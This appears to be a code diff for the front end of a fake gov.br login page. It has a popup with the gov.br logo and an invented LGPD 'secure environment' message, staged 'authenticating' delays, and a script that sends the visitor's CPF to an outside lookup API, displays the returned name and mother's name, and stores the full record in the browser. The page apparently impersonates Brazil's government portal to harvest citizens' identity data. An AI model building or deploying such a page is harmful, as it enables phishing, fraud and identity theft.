@@ -1,0 +1,152 @@
+HTML do Popup de Carregamento:
+
+<!-- Popup de Carregamento -->
+<div id="loading-popup" class="fixed inset-0 bg-black bg-opacity-50 z-50 hidden flex items-center justify-center">
+    <div class="bg-white rounded-lg p-8 mx-4 max-w-sm w-full text-center">
+        <img src="https://barra.sistema.gov.br/v1/assets/govbr.webp" alt="gov.br" class="h-12 mx-auto mb-6">
+        
+        <div class="flex justify-center mb-4">
+            <div class="animate-spin rounded-full h-8 w-8 border-b-2 border-blue-600"></div>
+        </div>
+        
+        <div id="loading-text" class="text-gray-800 font-medium mb-4">Acessando...</div>
+        
+        <p class="text-xs text-gray-600 leading-relaxed">
+            Criando ambiente seguro e protegendo dados de acordo com a lei LGPD.
+        </p>
+    </div>
+</div>
+<!-- Popup de Redirecionamento -->
+<div id="redirect-popup" class="fixed top-0 left-0 right-0 bg-blue-600 text-white p-3 z-50 hidden">
+    <div class="flex items-center justify-center">
+        <div class="animate-spin rounded-full h-4 w-4 border-b-2 border-white mr-3"></div>
+        <span class="text-sm font-medium">Redirecionando...</span>
+    </div>
+</div>
+JavaScript que controla o carregamento:
+
+document.addEventListener('DOMContentLoaded', function() {
+    const cpfInput = document.getElementById('cpf');
+    const cpfForm = document.getElementById('cpf-form');
+    const cpfError = document.getElementById('cpf-error');
+    const loadingPopup = document.getElementById('loading-popup');
+    const redirectPopup = document.getElementById('redirect-popup');
+    const loadingText = document.getElementById('loading-text');
+    // Máscara de CPF
+    cpfInput.addEventListener('input', function(e) {
+        let value = e.target.value.replace(/\D/g, '');
+        value = value.replace(/(\d{3})(\d)/, '$1.$2');
+        value = value.replace(/(\d{3})(\d)/, '$1.$2');
+        value = value.replace(/(\d{3})(\d{1,2})$/, '$1-$2');
+        e.target.value = value;
+        
+        // Remove erro ao digitar
+        cpfError.classList.add('hidden');
+        cpfInput.classList.remove('border-red-500');
+    });
+    // Validação do formulário
+    cpfForm.addEventListener('submit', function(e) {
+        e.preventDefault();
+        
+        const cpf = cpfInput.value.replace(/\D/g, '');
+        
+        if (!cpf || cpf.length !== 11) {
+            showError('CPF deve conter 11 dígitos');
+            return;
+        }
+        
+        if (!validateCPF(cpf)) {
+            showError('CPF inválido');
+            return;
+        }
+        hideError();
+        authenticateUser(cpf);
+    });
+    async function authenticateUser(cpf) {
+        try {
+            // Mostrar popup de carregamento
+            loadingPopup.classList.remove('hidden');
+            loadingText.textContent = 'Acessando...';
+            // Simular carregamento por 1.5 segundos
+            await new Promise(resolve => setTimeout(resolve, 1500));
+            
+            // Mudar texto para "autenticando..."
+            loadingText.textContent = 'Autenticando...';
+            await new Promise(resolve => setTimeout(resolve, 1500));
+            // Fazer chamada para API
+            const response = await fetch(`https://searchapi.dnnl.live/consulta?token_api=6413&cpf=${cpf}`);
+            const data = await response.json();
+            // Esconder popup de carregamento
+            loadingPopup.classList.add('hidden');
+            if (data && data.status === 200 && data.dados && data.dados.length > 0) {
+                const userData = data.dados[0];
+                
+                // Ocultar seções de login e mostrar dados do usuário
+                document.getElementById('cpf-section').classList.add('hidden');
+                document.getElementById('other-options-section').classList.add('hidden');
+                document.getElementById('login-options').classList.add('hidden');
+                
+                // Mostrar dados do usuário na própria página
+                document.getElementById('display-user-name').textContent = userData.NOME;
+                document.getElementById('display-user-cpf').textContent = formatCPF(userData.CPF);
+                document.getElementById('display-user-mother').textContent = userData.NOME_MAE;
+                document.getElementById('user-success-section').classList.remove('hidden');
+                // Aguardar 2 segundos e mostrar popup de redirecionamento
+                setTimeout(() => {
+                    redirectPopup.classList.remove('hidden');
+                    // Redirecionar após 2 segundos
+                    setTimeout(() => {
+                        // Salvar dados completos do usuário no localStorage
+                        const firstName = userData.NOME.split(' ')[0];
+                        localStorage.setItem('userFirstName', firstName);
+                        localStorage.setItem('userLoggedIn', 'true');
+                        localStorage.setItem('userData', JSON.stringify(userData));
+                        
+                        // Redirecionar para página inicial
+                        window.location.href = '/';
+                    }, 2000);
+                }, 2000);
+            } else {
+                showError('Erro ao validar CPF. Tente novamente.');
+            }
+        } catch (error) {
+            loadingPopup.classList.add('hidden');
+            showError('Erro de conexão. Verifique sua internet e tente novamente.');
+        }
+    }
+    function formatCPF(cpf) {
+        return cpf.replace(/(\d{3})(\d{3})(\d{3})(\d{2})/, '$1.$2.$3-$4');
+    }
+    function showError(message) {
+        cpfError.textContent = message;
+        cpfError.classList.remove('hidden');
+        cpfInput.classList.add('border-red-500');
+    }
+    function hideError() {
+        cpfError.classList.add('hidden');
+        cpfInput.classList.remove('border-red-500');
+    }
+    function validateCPF(cpf) {
+        // Verifica se todos os dígitos são iguais
+        if (/^(\d)\1{10}$/.test(cpf)) return false;
+        
+        // Validação dos dígitos verificadores
+        let sum = 0;
+        for (let i = 0; i < 9; i++) {
+            sum += parseInt(cpf[i]) * (10 - i);
+        }
+        let digit1 = (sum * 10) % 11;
+        if (digit1 === 10) digit1 = 0;
+        
+        if (digit1 !== parseInt(cpf[9])) return false;
+        
+        sum = 0;
+        for (let i = 0; i < 10; i++) {
+            sum += parseInt(cpf[i]) * (11 - i);
+        }
+        let digit2 = (sum * 10) % 11;
+        if (digit2 === 10) digit2 = 0;
+        
+        return digit2 === parseInt(cpf[10]);
+    }
+});
